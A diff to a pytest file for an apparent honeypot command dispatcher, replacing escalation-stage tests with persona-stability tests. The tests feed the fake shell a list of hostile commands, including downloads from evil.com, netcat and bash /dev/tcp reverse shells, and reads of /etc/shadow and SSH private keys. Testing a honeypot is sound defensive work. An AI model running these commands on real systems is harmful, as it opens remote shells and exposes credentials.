@@ -5,7 +5,7 @@ full dispatcher pipeline, and verifies:
   - identity agreement across all commands
   - no leakage of default persona names
   - timestamp coherence
-  - escalation behaviour
+  - persona stability across a heavy session (P1: no escalation/switching)
   - seed reproducibility
 """
 from __future__ import annotations
@@ -62,19 +62,16 @@ LEAKED_NAMES = {
 @pytest.fixture(scope="module")
 def student_paths():
     p = _PERSONAS_DIR / "profile.json"
-    e = _PERSONAS_DIR / "profile_escalation.json"
-    generate_profile_persona(STUDENT_PROFILE, p, e)
-    yield p, e
+    generate_profile_persona(STUDENT_PROFILE, p)
+    yield p
 
 
 @pytest.fixture(scope="module")
 def developer_paths():
     p = _PERSONAS_DIR / "_test_dev_profile.json"
-    e = _PERSONAS_DIR / "_test_dev_escalation.json"
-    generate_profile_persona(DEVELOPER_PROFILE, p, e)
-    yield p, e
+    generate_profile_persona(DEVELOPER_PROFILE, p)
+    yield p
     p.unlink(missing_ok=True)
-    e.unlink(missing_ok=True)
 
 
 def _make_dispatcher(persona: str = "profile") -> HoneypotCommandDispatcher:
@@ -257,102 +254,55 @@ class TestTimestamps:
 
 
 # ---------------------------------------------------------------------------
-# Escalation tests
+# Persona stability tests (P1: profile escalation / switching removed)
 # ---------------------------------------------------------------------------
 
-class TestEscalation:
+class TestProfilePersonaStable:
+    """The profile persona is fixed for the session; no escalation stages."""
 
-    def _drive_to_stage(self, disp: HoneypotCommandDispatcher, target_score: int) -> None:
-        heavy = [
-            "whoami", "uname -a", "id",
-            "cat /etc/passwd", "cat /etc/shadow",
-            "ps aux", "netstat -tulpn",
-            "cat /etc/sudoers", "sudo -l",
-            "find / -perm -4000",
-            "wget http://evil.com/shell",
-            "curl http://evil.com/x",
-            "nc -e /bin/sh 1.2.3.4 4444",
-            "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
-            "cat /root/.ssh/id_rsa",
-            "nmap -sV 10.0.0.0/24",
-        ]
-        for cmd in heavy:
-            _run(disp, cmd)
-            if disp.session.threat_score >= target_score:
-                break
+    _HEAVY = [
+        "whoami", "uname -a", "id",
+        "cat /etc/passwd", "cat /etc/shadow",
+        "ps aux", "netstat -tulpn",
+        "cat /etc/sudoers", "sudo -l",
+        "find / -perm -4000",
+        "wget http://evil.com/shell",
+        "curl http://evil.com/x",
+        "nc -e /bin/sh 1.2.3.4 4444",
+        "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
+        "cat /root/.ssh/id_rsa",
+        "nmap -sV 10.0.0.0/24",
+    ]
 
-    def test_stage1_adds_files_under_profile_home(self, student_paths) -> None:
+    def test_hostname_unchanged_after_heavy_session(self, student_paths) -> None:
         d = _make_dispatcher()
-        pre_overlay = set(d.session.overlay.entries.keys())
-
-        self._drive_to_stage(d, 51)
-        # Drain transition
-        for _ in range(8):
-            _run(d, "ls")
-
-        post_overlay = set(d.session.overlay.entries.keys())
-        new_paths = post_overlay - pre_overlay
-        assert new_paths, "Stage 1 escalation should add overlay entries"
-        for p in new_paths:
-            assert p.startswith("/home/kavya") or p == "/home", (
-                f"Escalation file '{p}' is not under profile home /home/kavya"
-            )
-
-    def test_hostname_unchanged_after_escalation(self, student_paths) -> None:
-        d = _make_dispatcher()
-        self._drive_to_stage(d, 51)
-        for _ in range(8):
-            _run(d, "ls")
+        for cmd in self._HEAVY:
+            _run(d, cmd)
         assert _run(d, "hostname").strip() == "kavya-laptop"
 
-    def test_username_unchanged_after_escalation(self, student_paths) -> None:
+    def test_username_unchanged_after_heavy_session(self, student_paths) -> None:
         d = _make_dispatcher()
-        self._drive_to_stage(d, 51)
-        for _ in range(8):
-            _run(d, "ls")
+        for cmd in self._HEAVY:
+            _run(d, cmd)
         assert _run(d, "whoami").strip() == "kavya"
+
+    def test_persona_name_never_changes(self, student_paths) -> None:
+        d = _make_dispatcher()
+        start = d.persona_name
+        for cmd in self._HEAVY:
+            _run(d, cmd)
+            assert d.persona_name == start, (
+                f"Profile persona changed to {d.persona_name} after {cmd!r}"
+            )
 
     def test_nothing_disappears(self, student_paths) -> None:
         d = _make_dispatcher()
         pre_home = _ls_names(d, "/home/kavya")
-
-        self._drive_to_stage(d, 51)
-        for _ in range(8):
-            _run(d, "ls")
-
+        for cmd in self._HEAVY:
+            _run(d, cmd)
         post_home = _ls_names(d, "/home/kavya")
         disappeared = pre_home - post_home
-        assert not disappeared, f"Entries vanished after escalation: {disappeared}"
-
-    def test_max_two_transitions(self, student_paths) -> None:
-        d = _make_dispatcher()
-        personas_seen = [d.persona_name]
-
-        heavy = [
-            "whoami", "uname -a", "id",
-            "cat /etc/passwd", "cat /etc/shadow",
-            "ps aux", "netstat -tulpn",
-            "cat /etc/sudoers", "sudo -l",
-            "find / -perm -4000",
-            "wget http://evil.com/shell",
-            "curl http://evil.com/x",
-            "nc -e /bin/sh 1.2.3.4 4444",
-            "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
-            "cat /root/.ssh/id_rsa",
-            "nmap -sV 10.0.0.0/24",
-        ]
-        for cmd in heavy:
-            _run(d, cmd)
-            if d.persona_name != personas_seen[-1]:
-                personas_seen.append(d.persona_name)
-
-        for _ in range(10):
-            _run(d, "ls")
-            if d.persona_name != personas_seen[-1]:
-                personas_seen.append(d.persona_name)
-
-        transitions = len(personas_seen) - 1
-        assert transitions <= 2, f"Too many transitions: {personas_seen}"
+        assert not disappeared, f"Entries vanished during session: {disappeared}"
 
     def test_attacker_file_survives(self, student_paths) -> None:
         d = _make_dispatcher()
@@ -360,9 +310,8 @@ class TestEscalation:
         pre = _ls_names(d, "/home/kavya")
         assert "test-file.txt" in pre
 
-        self._drive_to_stage(d, 51)
-        for _ in range(8):
-            _run(d, "ls")
+        for cmd in self._HEAVY:
+            _run(d, cmd)
 
         post = _ls_names(d, "/home/kavya")
         assert "test-file.txt" in post
@@ -376,22 +325,16 @@ class TestReproducibility:
 
     def test_same_seed_same_output(self) -> None:
         p1 = _PERSONAS_DIR / "_test_repro_1.json"
-        e1 = _PERSONAS_DIR / "_test_repro_1_esc.json"
         p2 = _PERSONAS_DIR / "_test_repro_2.json"
-        e2 = _PERSONAS_DIR / "_test_repro_2_esc.json"
 
         try:
-            generate_profile_persona(STUDENT_PROFILE, p1, e1)
-            generate_profile_persona(STUDENT_PROFILE, p2, e2)
+            generate_profile_persona(STUDENT_PROFILE, p1)
+            generate_profile_persona(STUDENT_PROFILE, p2)
 
             with open(p1) as f1, open(p2) as f2:
                 assert json.load(f1) == json.load(f2), (
                     "Same profile + same seed should produce identical persona JSON"
                 )
-            with open(e1) as f1, open(e2) as f2:
-                assert json.load(f1) == json.load(f2), (
-                    "Same profile + same seed should produce identical escalation JSON"
-                )
         finally:
-            for f in (p1, e1, p2, e2):
+            for f in (p1, p2):
                 f.unlink(missing_ok=True)
